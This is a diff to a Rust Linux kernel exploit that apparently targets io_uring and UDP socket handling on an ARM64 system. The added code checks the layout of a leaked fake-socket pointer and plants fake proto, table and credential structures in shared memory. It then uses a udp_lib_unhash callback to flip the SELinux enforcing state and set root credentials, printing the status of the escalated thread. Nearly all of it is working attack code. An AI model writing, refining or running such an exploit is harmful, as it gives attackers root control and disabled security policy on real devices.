@@ -999,11 +1332,11 @@ fn main() {
             let l3 = rel_ns(sh.enter[3].load(Ordering::Relaxed), sh.targets[3].load(Ordering::Relaxed));
             let l4 = rel_ns(sh.enter[4].load(Ordering::Relaxed), sh.targets[4].load(Ordering::Relaxed));
             let l5 = rel_ns(sh.enter[5].load(Ordering::Relaxed), sh.targets[5].load(Ordering::Relaxed));
-            println!("ATT att={} t={} bind_ok=1 bind_ns={} attach_us={} close_ns={} setup_ns={} mmap_ns={} fill_ns={} reclaim_us={} send_us={} send_rs={} p2ok={} ufd={} mism={} enforce={} l=[{},{},{},{},{}] d_eff={}",
+            println!("ATT att={} t={} bind_ok=1 bind_ns={} attach_us={} close_ns={} setup_ns={} mmap_ns={} fill_ns={} reclaim_us={} send_us={} send_rs={} p2ok={} ufd={} mism={} enforce={} l=[{},{},{},{},{}] d_eff={} s2phase={}",
                 att, t,
                 cyc_to_ns(sh.exit[1].load(Ordering::Relaxed).saturating_sub(sh.enter[1].load(Ordering::Relaxed)) as u64),
                 attach_ns / 1000, close_ns, setup_ns, mmap_ns, fill_ns, reclaim_ns / 1000,
-                send_ns / 1000, send_rs, p2ok, ufd, mismatches.len(), enforce_now, l1, l2, l3, l4, l5, d_eff_ns);
+                send_ns / 1000, send_rs, p2ok, ufd, mismatches.len(), enforce_now, l1, l2, l3, l4, l5, d_eff_ns, stage2_phase);
 
             if !mismatches.is_empty() {
                 total_mismatch_attempts += 1;
@@ -1014,6 +1347,13 @@ fn main() {
                         if m.map_id == 0 { "rings" } else { "sqes" }, m.off, slot, field, m.got, m.exp);
                 }
                 if stage == 1 {
+                    let (hit_map, hit_slot) = match mismatch_slot_and_map(&mismatches) {
+                        Some(v) => v,
+                        None => {
+                            println!("STAGE1_LAYOUT_INVALID att={} t={} mism={} (mismatches span multiple maps/slots)", att, t, mismatches.len());
+                            break 'rounds;
+                        }
+                    };
                     let pid = std::process::id();
                     let mut tid = sh.worker_tid.load(Ordering::Acquire);
                     for _ in 0..1000 {
@@ -1021,7 +1361,9 @@ fn main() {
                         thread::sleep(std::time::Duration::from_millis(1));
                         tid = sh.worker_tid.load(Ordering::Acquire);
                     }
-                    println!("STAGE1_HIT att={} t={} enforce={} mism={} pid={} worker_tid={} elapsed_ms={}", att, t, enforce_now, mismatches.len(), pid, tid, elapsed_ms(start_cyc));
+                    println!("STAGE1_HIT att={} t={} enforce={} mism={} pid={} worker_tid={} hit_map={} hit_slot={} elapsed_ms={}",
+                        att, t, enforce_now, mismatches.len(), pid, tid,
+                        if hit_map == 0 { "rings" } else { "sqes" }, hit_slot, elapsed_ms(start_cyc));
                     let mut parsed: Option<(u64, u64, u64)> = None;
                     let mut parse_err: i32 = 0;
                     let parse_start = rd_cycles();
@@ -1037,20 +1379,68 @@ fn main() {
                     }
                     println!("STAGE1_PARSE pid={} worker_tid={} tries={} parse_us={} found={} elapsed_ms={}", pid, tid, parse_tries, cyc_to_ns(rd_cycles().saturating_sub(parse_start)) / 1000, parsed.is_some(), elapsed_ms(start_cyc));
                     match parsed {
-                        Some((x21, x22, x19)) if x21 == x22 && valid_task_ptr(x21) => {
+                        Some((x21, x22, x19)) if x21 == x22 && valid_task_ptr(x21) && valid_direct_ptr(x19) => {
+                            // The WARN x19 is the stale fake sock pointer
+                            // (block_va + slot*0x4c0). Recover the order-3 block
+                            // base and require 32 KiB alignment before writing
+                            // the fake proto/table/cred tail at block_va+0x7b80.
+                            let slot_span = (hit_slot as u64).checked_mul(OBJ_SIZE as u64);
+                            let block_va_opt = slot_span.and_then(|sp| x19.checked_sub(sp));
+                            let block_va_ok = match (block_va_opt, slot_span) {
+                                (Some(b), Some(sp)) => {
+                                    valid_direct_ptr(b)
+                                        && (b & (MAP_LEN as u64 - 1)) == 0
+                                        && x19 == b.wrapping_add(sp)
+                                }
+                                _ => false,
+                            };
+                            let boot_after = rd_boot_id();
+                            if !block_va_ok || boot_after != boot_id {
+                                println!("STAGE1_LEAK_INVALID pid={} worker_tid={} x21={:#x} x22={:#x} x19={:#x} slot={} block_va={:#x} block_ok={} boot_same={}",
+                                    pid, tid, x21, x22, x19, hit_slot, block_va_opt.unwrap_or(0), block_va_ok, boot_after == boot_id);
+                                break 'rounds;
+                            }
+                            let block_va = block_va_opt.unwrap();
+                            let block_user = if hit_map == 0 { rings } else { sqes };
+                            let fake_proto_va = block_va + (FAKE_PROTO_OFF as u64);
+                            let fake_table_va = block_va + (FAKE_TABLE_OFF as u64);
+                            let hs1_prep_va = block_va + (FAKE_HS1_PREP_OFF as u64);
+                            let hs2_prep_va = block_va + (FAKE_HS2_PREP_OFF as u64);
+                            let hs2_final_va = block_va + (FAKE_HS2_FINAL_OFF as u64);
+                            let fake_tsec_va = block_va + (FAKE_TSEC_OFF as u64);
+                            let fake_cred_va = block_va + (FAKE_CRED_OFF as u64);
+                            init_tail(
+                                block_user,
+                                fake_proto_va,
+                                fake_table_va,
+                                hs1_prep_va,
+                                hs2_prep_va,
+                                hs2_final_va,
+                                fake_tsec_va,
+                                fake_cred_va,
+                                root_user,
+                                init_user_ns,
+                                init_groups,
+                            );
+                            let ctx = Stage2Ctx { callback: cb_unhash, fake_proto: fake_proto_va, init_net, target };
+                            stage2_prep_tmpl = build_fake_sock_stage2_prep(&ctx, selinux_state);
+                            stage2_final_tmpl = build_fake_sock_stage2_final(&ctx, x21, fake_cred_va);
+                            stage2_block_user = block_user;
+                            stage2_block_va = block_va;
+                            stage2_phase = 0;
                             task_ptr = x21;
                             stage = 2;
                             sh.stage2_armed.store(true, Ordering::Release);
-                            println!("STAGE1_LEAK pid={} worker_tid={} task={:#x} x22={:#x} fake_sk={:#x} valid=1 raw_err={} real_cred_target={:#x} cred_target={:#x} elapsed_ms={}",
-                                pid, tid, x21, x22, x19, parse_err, task_ptr + TASK_REAL_CRED_OFF, task_ptr + TASK_CRED_OFF, elapsed_ms(start_cyc));
-                            println!("STAGE2_ARMED att={} next_t={} callback={:#x} real_cred_target={:#x} cred_target={:#x} elapsed_ms={}",
-                                att, t + 1, CFI_UDP_LIB_UNHASH, task_ptr + TASK_REAL_CRED_OFF, task_ptr + TASK_CRED_OFF, elapsed_ms(start_cyc));
+                            println!("STAGE1_LEAK pid={} worker_tid={} task={:#x} x22={:#x} fake_sk={:#x} valid=1 raw_err={} slot={} block_va={:#x} block_user={:#x} fake_cred={:#x} elapsed_ms={}",
+                                pid, tid, x21, x22, x19, parse_err, hit_slot, block_va, block_user as u64, fake_cred_va, elapsed_ms(start_cyc));
+                            println!("STAGE2_ARMED att={} next_t={} callback={:#x} fake_proto={:#x} fake_table={:#x} fake_cred={:#x} table_prep=({:#x},{:#x}) mask=0 enforce={} elapsed_ms={}",
+                                att, t + 1, cb_unhash, fake_proto_va, fake_table_va, fake_cred_va, hs1_prep_va, hs2_prep_va, read_enforce(), elapsed_ms(start_cyc));
                             t += 1;
                             continue;
                         }
                         Some((x21, x22, x19)) => {
-                            println!("STAGE1_LEAK_INVALID pid={} worker_tid={} x21={:#x} x22={:#x} x19={:#x} valid={} raw_err={}",
-                                pid, tid, x21, x22, x19, valid_task_ptr(x21), parse_err);
+                            println!("STAGE1_LEAK_INVALID pid={} worker_tid={} x21={:#x} x22={:#x} x19={:#x} valid_task={} valid_direct={} raw_err={}",
+                                pid, tid, x21, x22, x19, valid_task_ptr(x21), valid_direct_ptr(x19), parse_err);
                             break 'rounds;
                         }
                         None => {
@@ -1059,61 +1449,114 @@ fn main() {
                         }
                     }
                 } else {
-                    println!("STAGE2_HIT att={} t={} enforce={} mism={} root_flag={} root_done={} elapsed_ms={}",
-                        att, t, enforce_now, mismatches.len(),
-                        sh.root_flag.load(Ordering::Acquire), sh.root_done.load(Ordering::Acquire), elapsed_ms(start_cyc));
-                    let deadline = rd_cycles() as i64 + ns_to_cyc(300_000_000);
-                    while !sh.root_done.load(Ordering::Acquire) && (rd_cycles() as i64) < deadline {
-                        thread::sleep(std::time::Duration::from_millis(1));
-                    }
-                    println!("ROOT_RESULT att={} t={} root_flag={} root_done={} root_tid={} uid_before={} euid_before={} gid_before={} egid_before={} setresgid_ret={} setresgid_errno={} setresuid_ret={} setresuid_errno={} uid_after={} euid_after={} gid_after={} egid_after={} enforce={} elapsed_ms={}",
-                        att, t,
-                        sh.root_flag.load(Ordering::Acquire), sh.root_done.load(Ordering::Acquire),
-                        sh.root_tid.load(Ordering::Relaxed),
-                        sh.root_uid_before.load(Ordering::Relaxed), sh.root_euid_before.load(Ordering::Relaxed),
-                        sh.root_gid_before.load(Ordering::Relaxed), sh.root_egid_before.load(Ordering::Relaxed),
-                        sh.root_setres_rg.load(Ordering::Relaxed), sh.root_setres_errg.load(Ordering::Relaxed),
-                        sh.root_setres_ru.load(Ordering::Relaxed), sh.root_setres_erru.load(Ordering::Relaxed),
-                        sh.root_uid_after.load(Ordering::Relaxed), sh.root_euid_after.load(Ordering::Relaxed),
-                        sh.root_gid_after.load(Ordering::Relaxed), sh.root_egid_after.load(Ordering::Relaxed),
-                        read_enforce(), elapsed_ms(start_cyc));
-                    let rtid = sh.root_tid.load(Ordering::Relaxed);
-                    let status_path = format!("/proc/self/task/{}/status", rtid);
-                    match std::fs::read_to_string(&status_path) {
-                        Ok(stext) => {
-                            let mut printed = 0usize;
-                            for line in stext.lines() {
-                                if line.starts_with("Name:")
-                                    || line.starts_with("Uid:")
-                                    || line.starts_with("Gid:")
-                                    || line.starts_with("CapInh:")
-                                    || line.starts_with("CapPrm:")
-                                    || line.starts_with("CapEff:")
-                                    || line.starts_with("CapBnd:")
-                                    || line.starts_with("CapAmb:")
-                                    || line.starts_with("NoNewPrivs:")
-                                    || line.starts_with("Seccomp:")
-                                {
-                                    println!("ROOT_THREAD_STATUS {}", line);
-                                    printed += 1;
+                    let (hit_map, hit_slot) = match mismatch_slot_and_map(&mismatches) {
+                        Some(v) => v,
+                        None => {
+                            println!("STAGE2_LAYOUT_INVALID att={} t={} phase={} mism={} (mismatches span multiple maps/slots)",
+                                att, t, stage2_phase, mismatches.len());
+                            break 'rounds;
+                        }
+                    };
+                    let map_name = if hit_map == 0 { "rings" } else { "sqes" };
+                    // udp_lib_unhash clears skc_node.pprev@0x70 (and in the
+                    // final template skc_portaddr_node.pprev@0x20) after the
+                    // hlist unlinks. The receive path alone only touches
+                    // 0xd8/0xe0/0xe8/0x100/0x108, so a cleared 0x70 is proof
+                    // the unlink callback executed in this attempt's page.
+                    let cb70 = has_field_cleared(&mismatches, 0x70);
+                    let cb20 = has_field_cleared(&mismatches, 0x20);
+                    if stage2_phase == 0 {
+                        if cb70 {
+                            println!("STAGE2_PREP_HIT att={} t={} slot={} map={} cb70=1 cb20={} enforce={} mism={} elapsed_ms={}",
+                                att, t, hit_slot, map_name, cb20, read_enforce(), mismatches.len(), elapsed_ms(start_cyc));
+                            let hs2_final_va = stage2_block_va + (FAKE_HS2_FINAL_OFF as u64);
+                            switch_fake_table_final(stage2_block_user, selinux_state, hs2_final_va);
+                            stage2_phase = 1;
+                            println!("STAGE2_FINAL_ARMED att={} next_t={} enforce={} table_hash={:#x} table_hash2={:#x} mask=0 hs2_count=1 hs2_lock=0 elapsed_ms={}",
+                                att, t + 1, read_enforce(), selinux_state.wrapping_sub(8), hs2_final_va, elapsed_ms(start_cyc));
+                        } else {
+                            println!("STAGE2_PREP_CANDIDATE att={} t={} slot={} map={} cb70=0 enforce={} mism={} elapsed_ms={} (unlink did not run; retrying prep)",
+                                att, t, hit_slot, map_name, read_enforce(), mismatches.len(), elapsed_ms(start_cyc));
+                        }
+                        t += 1;
+                        continue;
+                    } else if stage2_phase == 1 {
+                        if cb70 {
+                            // Final callback ran. The primary count at
+                            // selinux_state+0 was already decremented once
+                            // (0x01010001 -> 0x01010000). Never issue another
+                            // final callback: a second decrement would turn
+                            // the enforcing byte 0x00 into 0xff.
+                            stage2_phase = 2;
+                            println!("STAGE2_FINAL_HIT att={} t={} slot={} map={} cb70=1 cb20={} task={:#x} enforce={} mism={} root_flag={} root_done={} elapsed_ms={}",
+                                att, t, hit_slot, map_name, cb20, task_ptr, read_enforce(), mismatches.len(),
+                                sh.root_flag.load(Ordering::Acquire), sh.root_done.load(Ordering::Acquire), elapsed_ms(start_cyc));
+                            let deadline = rd_cycles() as i64 + ns_to_cyc(500_000_000);
+                            while !sh.root_done.load(Ordering::Acquire) && (rd_cycles() as i64) < deadline {
+                                thread::sleep(std::time::Duration::from_millis(1));
+                            }
+                            println!("ROOT_RESULT att={} t={} root_flag={} root_done={} root_tid={} uid_before={} euid_before={} gid_before={} egid_before={} setresgid_ret={} setresgid_errno={} setresuid_ret={} setresuid_errno={} uid_after={} euid_after={} gid_after={} egid_after={} exec_ret={} exec_errno={} enforce={} boot_same={} elapsed_ms={}",
+                                att, t,
+                                sh.root_flag.load(Ordering::Acquire), sh.root_done.load(Ordering::Acquire),
+                                sh.root_tid.load(Ordering::Relaxed),
+                                sh.root_uid_before.load(Ordering::Relaxed), sh.root_euid_before.load(Ordering::Relaxed),
+                                sh.root_gid_before.load(Ordering::Relaxed), sh.root_egid_before.load(Ordering::Relaxed),
+                                sh.root_setres_rg.load(Ordering::Relaxed), sh.root_setres_errg.load(Ordering::Relaxed),
+                                sh.root_setres_ru.load(Ordering::Relaxed), sh.root_setres_erru.load(Ordering::Relaxed),
+                                sh.root_uid_after.load(Ordering::Relaxed), sh.root_euid_after.load(Ordering::Relaxed),
+                                sh.root_gid_after.load(Ordering::Relaxed), sh.root_egid_after.load(Ordering::Relaxed),
+                                sh.root_exec_ret.load(Ordering::Relaxed), sh.root_exec_errno.load(Ordering::Relaxed),
+                                read_enforce(), rd_boot_id() == boot_id, elapsed_ms(start_cyc));
+                            let rtid = sh.root_tid.load(Ordering::Relaxed);
+                            let status_path = format!("/proc/self/task/{}/status", rtid);
+                            match std::fs::read_to_string(&status_path) {
+                                Ok(stext) => {
+                                    let mut printed = 0usize;
+                                    for line in stext.lines() {
+                                        if line.starts_with("Name:")
+                                            || line.starts_with("Uid:")
+                                            || line.starts_with("Gid:")
+                                            || line.starts_with("CapInh:")
+                                            || line.starts_with("CapPrm:")
+                                            || line.starts_with("CapEff:")
+                                            || line.starts_with("CapBnd:")
+                                            || line.starts_with("CapAmb:")
+                                            || line.starts_with("NoNewPrivs:")
+                                            || line.starts_with("Seccomp:")
+                                        {
+                                            println!("ROOT_THREAD_STATUS {}", line);
+                                            printed += 1;
+                                        }
+                                    }
+                                    println!("ROOT_THREAD_STATUS_READ path={} bytes={} printed={}", status_path, stext.len(), printed);
+                                }
+                                Err(e) => {
+                                    println!("ROOT_THREAD_STATUS_READ_ERR path={} errno={} err={:?}", status_path, e.raw_os_error().unwrap_or(0), e);
                                 }
                             }
-                            println!("ROOT_THREAD_STATUS_READ path={} bytes={} printed={}", status_path, stext.len(), printed);
+                            let ctx_path = format!("/proc/self/task/{}/attr/current", rtid);
+                            match std::fs::read_to_string(&ctx_path) {
+                                Ok(ctext) => {
+                                    println!("ROOT_THREAD_CONTEXT path={} value={}", ctx_path, ctext.trim_end_matches(|c: char| c == '\0' || c == '\n' || c == '\r'));
+                                }
+                                Err(e) => {
+                                    println!("ROOT_THREAD_CONTEXT_ERR path={} errno={} err={:?}", ctx_path, e.raw_os_error().unwrap_or(0), e);
+                                }
+                            }
+                            break 'rounds;
+                        } else {
+                            // The page saw only receive-path writes (or no
+                            // writes); udp_lib_unhash did not run. Safe to
+                            // retry with a fresh final template and a reset
+                            // secondary hslot before the next send.
+                            println!("STAGE2_FINAL_CANDIDATE att={} t={} slot={} map={} cb70=0 cb20={} enforce={} mism={} elapsed_ms={} (unlink did not run; retrying final)",
+                                att, t, hit_slot, map_name, cb20, read_enforce(), mismatches.len(), elapsed_ms(start_cyc));
+                            t += 1;
+                            continue;
                         }
-                        Err(e) => {
-                            println!("ROOT_THREAD_STATUS_READ_ERR path={} errno={} err={:?}", status_path, e.raw_os_error().unwrap_or(0), e);
-                        }
+                    } else {
+                        break 'rounds;
                     }
-                    let ctx_path = format!("/proc/self/task/{}/attr/current", rtid);
-                    match std::fs::read_to_string(&ctx_path) {
-                        Ok(ctext) => {
-                            println!("ROOT_THREAD_CONTEXT path={} value={}", ctx_path, ctext.trim_end_matches(|c: char| c == '\0' || c == '\n' || c == '\r'));
-                        }
-                        Err(e) => {
-                            println!("ROOT_THREAD_CONTEXT_ERR path={} errno={} err={:?}", ctx_path, e.raw_os_error().unwrap_or(0), e);
-                        }
-                    }
-                    break 'rounds;
                 }
             }
 
